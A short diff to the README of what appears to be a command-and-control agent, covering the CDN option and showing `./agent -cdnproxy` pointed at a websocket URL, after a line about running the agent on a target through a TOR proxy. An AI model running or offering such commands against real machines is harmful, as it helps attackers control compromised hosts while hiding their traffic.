@@ -141,7 +141,7 @@ On your target, run `./agent`, it will automatically use TOR proxy (`socks5://12
 
 ### CDN
 
-Same build proccess, use your domain name as CC IP, to use it:
+Same build proccess, use your domain name as CC IP
 
 ```bash
 ./agent -cdnproxy "wss://example.com/path/to/websocket/server"
